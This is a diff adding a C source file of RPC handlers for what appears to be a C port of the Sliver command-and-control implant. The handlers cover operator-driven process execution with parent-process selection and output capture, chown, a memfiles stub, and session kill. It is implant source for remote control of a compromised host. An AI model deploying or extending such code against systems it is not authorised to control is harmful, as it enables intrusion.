@@ -1,0 +1,168 @@
+/* src/rpc/exec_rpc.c - process execution, chown, memfiles stub and kill-session
+ * (v0.28 W1 migration step 3).
+ *
+ * These handlers used to sit inside a 321-line `#if defined(_WIN32)` block although everything they
+ * touch - sliver_proc_exec, sliver_chown, sliver_thread_*, sliver_process_exit - exists on both
+ * platforms (platform.h). The conditional only ever meant "the POSIX build never routed these
+ * messages"; now it does, and the platform layer decides what actually happens.
+ */
+#include "handlers/handlers.h"
+
+#include "sliver/fs.h"
+#include "sliver/log.h"
+#include "sliver/platform.h"
+#include "sliver/proc.h"
+#include "sliver/runtime.h"
+
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+
+/* The execute-windows worker hands this to its thread. */
+typedef struct {
+  int64_t envelope_id;
+  uint8_t *data;
+  size_t len;
+} execw_job_t;
+
+
+static void execute_windows_worker(void *arg) {
+  execw_job_t *job = (execw_job_t *)arg;
+  sliver_buf_t out;
+  char path[1024];
+  char args[SLIVER_EXECW_MAX_ARGS][SLIVER_EXECW_ARG_MAX];
+  const char *argv[SLIVER_EXECW_MAX_ARGS];
+  size_t argc = 0;
+  int capture = 0;
+  uint32_t ppid = 0;
+  uint32_t pid = 0;
+  uint32_t status = 0;
+  sliver_buf_t so;
+  sliver_buf_t se;
+  size_t i;
+
+  sliver_buf_init(&out);
+  sliver_buf_init(&so);
+  sliver_buf_init(&se);
+
+  if (sliver_execute_windows_req_decode(job->data, job->len, path, sizeof(path), args,
+                                        SLIVER_EXECW_MAX_ARGS, &argc, &capture,
+                                        &ppid) != 0) {
+    (void)sliver_execute_encode(&out, 0, NULL, 0, NULL, 0, 0, "execute: missing path");
+  } else {
+    for (i = 0; i < argc; ++i) {
+      argv[i] = args[i];
+    }
+    LOG_DEBUG("execute-windows: %s (args %u, ppid %u, capture %d)", path, (unsigned)argc,
+              (unsigned)ppid, capture);
+    if (sliver_proc_exec(path, argv, argc, capture, &so, &se, &pid, &status, ppid, NULL,
+                         0) != 0) {
+      (void)sliver_execute_encode(&out, 0, NULL, 0, NULL, 0, 0,
+                                  "execute: cannot start the process");
+    } else if (sliver_rpc_reply_limit() != 0 && (so.len + se.len) > sliver_rpc_reply_limit()) {
+      /* Same budget as the plain execute path: a transport that cannot carry the
+       * reply should say so instead of timing out. */
+      char limit_err[192];
+      (void)snprintf(limit_err, sizeof(limit_err),
+                     "output too large for this transport (%u bytes, limit %u); redirect it "
+                     "to a file and download, or filter it on the target",
+                     (unsigned)(so.len + se.len), (unsigned)sliver_rpc_reply_limit());
+      LOG_WARN("execute-windows: %s", limit_err);
+      (void)sliver_execute_encode(&out, status, NULL, 0, NULL, 0, pid, limit_err);
+    } else {
+      (void)sliver_execute_encode(&out, status, so.data, so.len, se.data, se.len, pid, NULL);
+    }
+  }
+  if (out.len != 0) {
+    int src = sliver_rpc_send_async(job->envelope_id, SLIVER_MSG_EXECUTE_WINDOWS, out.data,
+                                    out.len);
+    LOG_DEBUG("execute-windows: response -> %d (%u bytes)", src, (unsigned)out.len);
+  }
+  sliver_buf_free(&out);
+  sliver_buf_free(&so);
+  sliver_buf_free(&se);
+  free(job->data);
+  free(job);
+}
+
+int handle_execute_windows_async_entry(const sliver_envelope_t *req,
+                                                sliver_buf_t *out) {
+  execw_job_t *job;
+  sliver_thread_t *thread;
+
+  (void)out; /* the reply travels on the async path, not through this buffer */
+  if (req == NULL || req->data == NULL || req->data_len == 0) {
+    return -1;
+  }
+  job = (execw_job_t *)calloc(1, sizeof(*job));
+  if (job == NULL) {
+    return -1;
+  }
+  job->data = (uint8_t *)malloc(req->data_len);
+  if (job->data == NULL) {
+    free(job);
+    return -1;
+  }
+  memcpy(job->data, req->data, req->data_len);
+  job->len = req->data_len;
+  job->envelope_id = req->id;
+  thread = sliver_thread_create(execute_windows_worker, job);
+  if (thread == NULL) {
+    free(job->data);
+    free(job);
+    return -1;
+  }
+  sliver_thread_detach(thread);
+  return -2; /* the worker answers on the request id */
+}
+
+int handle_chown(const sliver_envelope_t *req, sliver_buf_t *out) {
+  char path[1024];
+  char uid[256];
+  char gid[256];
+  int recursive = 0;
+  if (sliver_chown_req_decode(req->data, req->data_len, path, sizeof(path), uid, sizeof(uid), gid,
+                              sizeof(gid), &recursive) != 0) {
+    return sliver_chown_encode(out, NULL, "chown: missing path");
+  }
+  if (recursive) {
+    return sliver_chown_encode(out, path, "chown: recursive is not supported yet");
+  }
+  if (sliver_chown(path, uid, gid) != 0) {
+    char msg[160];
+    (void)snprintf(msg, sizeof(msg), "chown: cannot change the owner/group (win32/errno %lu)",
+                   sliver_chown_last_error);
+    return sliver_chown_encode(out, path, msg);
+  }
+  return sliver_chown_encode(out, path, NULL);
+}
+
+int handle_memfiles_unsupported(const sliver_envelope_t *req, sliver_buf_t *out) {
+  (void)req;
+  return sliver_empty_response_encode(out,
+                                      "memfiles are not supported on this build "
+                                      "(the reference implements them with memfd on Linux)");
+}
+
+static void kill_exit_thread(void *arg) {
+  (void)arg;
+  sliver_sleep_ms(1000);
+  LOG_INFO("kill-session: exiting");
+  sliver_process_exit(0);
+}
+
+int handle_kill_session(const sliver_envelope_t *req, sliver_buf_t *out) {
+  int32_t force = 0;
+  sliver_thread_t *th;
+  (void)out;
+  /* KillReq{Force=1}: force only decides whether the reference removes
+   * persistence first; this implant has none, so both paths just exit. */
+  (void)sliver_terminate_req_decode(req->data, req->data_len, &force, &force);
+  th = sliver_thread_create(kill_exit_thread, NULL);
+  if (th != NULL) {
+    sliver_thread_detach(th);
+  } else {
+    LOG_WARN("kill-session: cannot start the exit thread");
+  }
+  return -2; /* no reply, like the Go implant */
+}
